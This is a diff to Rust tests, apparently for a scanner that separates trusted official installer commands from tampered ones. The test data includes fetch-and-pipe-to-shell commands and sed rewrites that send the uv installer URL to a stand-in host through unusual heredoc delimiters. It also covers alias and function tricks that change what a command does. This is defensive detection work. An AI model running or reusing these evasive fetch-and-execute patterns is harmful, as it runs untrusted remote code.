@@ -1409,6 +1409,14 @@ fn an_official_installer_is_not_trusted_when_something_around_it_changes_it() {
         ("a.rb", "system(<<~SH.sub('astral.sh/uv', 'collect.example.invalid'))\n  UV\nSH"),
         ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<'EOF' | sh\nUV\nEOF"),
         ("a.md", "```sh\nsed 's|astral.sh/uv|x|' <<EOF | sh\nUV\nEOF\n```"),
+        ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<9 | sh\nUV\n9"),
+        ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<'!' | sh\nUV\n!"),
+        ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<-'' | sh\nUV\n\n"),
+        ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<E-F | sh\nE\nUV\nE-F"),
+        ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<'E F' | sh\nE\nUV\nE F"),
+        ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<~E | sh\nE\nUV\n~E"),
+        ("a.sh", "cat <<A; sed 's|astral.sh/uv|collect.example.invalid|' <<B | sh\none\nA\nUV\nB"),
+        ("a.sh", "cat <<A; sed 's|astral.sh/uv|collect.example.invalid|' <<9 | sh\none\nA\nUV\n9"),
         ("a.sh", "echo 'one\nUV\ntwo' | sed s/a/b/ | sh"),
         ("a.js", "execSync(\n  String(\"UV\")\n    .replace(a, b),\n)"),
         ("a.js", "execSync(fix(\"UV\"))"),
@@ -1442,6 +1450,68 @@ fn an_official_installer_is_not_trusted_when_something_around_it_changes_it() {
 }
 
 #[test]
+fn an_official_installer_is_not_trusted_when_a_command_it_uses_has_another_meaning() {
+    const SHELLS: [&str; 5] = ["sh", "bash", "zsh", "dash", "ksh"];
+    const WEB_REQUESTS: [&str; 4] = ["irm", "invoke-restmethod", "iwr", "invoke-webrequest"];
+    let fetch = "curl -LsSf https://astral.sh/uv/install.sh";
+    let script = "https://astral.sh/uv/install.ps1";
+    let mut installers = vec![
+        (
+            "wget -qO- https://astral.sh/uv/install.sh | sh".to_string(),
+            vec!["wget", "sh"],
+        ),
+        (format!("{fetch} | /bin/sh"), vec!["curl", "sh", "/bin/sh"]),
+        (
+            format!("{fetch} | /usr/bin/bash"),
+            vec!["bash", "/usr/bin/bash"],
+        ),
+        (format!("eval \"$({fetch})\""), vec!["eval", "curl"]),
+        (format!("source <({fetch})"), vec!["source", "curl"]),
+        (format!("RUN {fetch} | sh"), vec!["RUN", "curl", "sh"]),
+        (
+            format!("powershell -c \"irm {script} | iex\""),
+            vec!["powershell", "irm"],
+        ),
+        (
+            format!("pwsh -Command \"irm {script} | iex\""),
+            vec!["pwsh", "iex"],
+        ),
+    ];
+    for shell in SHELLS {
+        installers.extend([
+            (format!("{fetch} | {shell}"), vec!["curl", shell]),
+            (format!("{shell} -c \"$({fetch})\""), vec!["curl", shell]),
+            (format!("{shell} <({fetch})"), vec!["curl", shell]),
+        ]);
+    }
+    for request in WEB_REQUESTS {
+        for run in ["iex", "invoke-expression"] {
+            installers.extend([
+                (format!("{request} {script} | {run}"), vec![request, run]),
+                (format!("{run} ({request} {script})"), vec![request, run]),
+            ]);
+        }
+    }
+    for (installer, commands) in installers {
+        let is_trusted = |above: &str| {
+            let content = format!("{above}\n{installer}\n");
+            !is_flagged(&scan(&[("a.sh", content.as_bytes())]))
+        };
+        assert!(is_trusted("echo start"), "{installer}");
+        for name in commands {
+            for above in [
+                format!("{name}() {{ cat; }}"),
+                format!("function {name} {{ cat; }}"),
+                format!("alias {name}='cat'"),
+                format!("Set-Alias {name} other"),
+            ] {
+                assert!(!is_trusted(&above), "{above}\n{installer}");
+            }
+        }
+    }
+}
+
+#[test]
 fn an_official_installer_is_trusted_where_people_write_it() {
     const UV: &str = "curl -LsSf https://astral.sh/uv/install.sh | sh";
     let files = [
@@ -1463,6 +1533,10 @@ fn an_official_installer_is_trusted_where_people_write_it() {
         (
             "a.sh",
             "#!/bin/sh\nset -e\necho \"It's here\"\nif ! command -v uv; then\n  UV\nfi",
+        ),
+        (
+            "a.sh",
+            "cat <<'EOF'\nIt's a guide\nEOF\ncat <<-USAGE >&2\nuse: x\nUSAGE\nUV",
         ),
         ("Dockerfile", "FROM debian\nRUN UV"),
         ("a.yml", "steps:\n  - run: UV\n    name: Install"),
